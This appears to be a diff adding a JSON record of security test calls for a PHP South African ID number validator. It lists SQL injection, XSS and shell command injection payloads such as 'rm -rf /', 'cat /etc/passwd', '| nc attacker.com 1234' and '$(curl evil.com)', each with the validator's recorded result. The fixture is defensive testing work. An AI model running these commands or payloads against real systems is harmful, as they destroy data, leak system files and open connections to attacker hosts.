@@ -1,0 +1,268 @@
+[
+    {
+        "testClass": "Feature\\SecurityValidationTest",
+        "test": "sqlInjectionProtection",
+        "dataSet": null,
+        "calls": [
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "'; DROP TABLE users; --"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "' OR '1'='1"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "); DELETE FROM citizens WHERE 1=1; --"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "' UNION SELECT * FROM passwords --"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "\"; DROP DATABASE production; --"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "' AND 1=1 --"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "' OR SLEEP(5) --"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "8001015009087 DELETE FROM citizens WHERE name='admin'; --"
+                ],
+                "result": true
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "8001015009087' OR '1'='1"
+                ],
+                "result": false
+            }
+        ]
+    },
+    {
+        "testClass": "Feature\\SecurityValidationTest",
+        "test": "xssProtection",
+        "dataSet": null,
+        "calls": [
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "<script>alert(\"XSS\")</script>"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "<img src=x onerror=alert(1)>"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "javascript:alert(1)//"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "<iframe src=\"javascript:alert(1)\"></iframe>"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "\"><script>alert(String.fromCharCode(88,83,83))</script>"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "<svg/onload=alert(1)>"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "<script>alert(\"XSS\")</script>8001015009087"
+                ],
+                "result": true
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "8001015009087<img src=x onerror=alert(1)>"
+                ],
+                "result": false
+            }
+        ]
+    },
+    {
+        "testClass": "Feature\\SecurityValidationTest",
+        "test": "commandInjectionProtection",
+        "dataSet": null,
+        "calls": [
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "; rm -rf /"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    " && cat /etc/passwd"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    " | nc attacker.com 1234"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "`whoami`"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "$(curl evil.com)"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "; shutdown -h now"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "8001015009087; rm -rf /"
+                ],
+                "result": true
+            }
+        ]
+    },
+    {
+        "testClass": "Feature\\SecurityValidationTest",
+        "test": "malformedUnicode",
+        "dataSet": null,
+        "calls": [
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    {
+                        "bytes": "c328"
+                    }
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    {
+                        "bytes": "a0a1"
+                    }
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    {
+                        "bytes": "e28228"
+                    }
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "\ud800\udf3c"
+                ],
+                "result": false
+            },
+            {
+                "class": "MarjovanLier\\SouthAfricanIDValidator\\SouthAfricanIDValidator",
+                "method": "luhnIDValidate",
+                "arguments": [
+                    "\ud800\udf3c8001015009087"
+                ],
+                "result": true
+            }
+        ]
+    }
+]
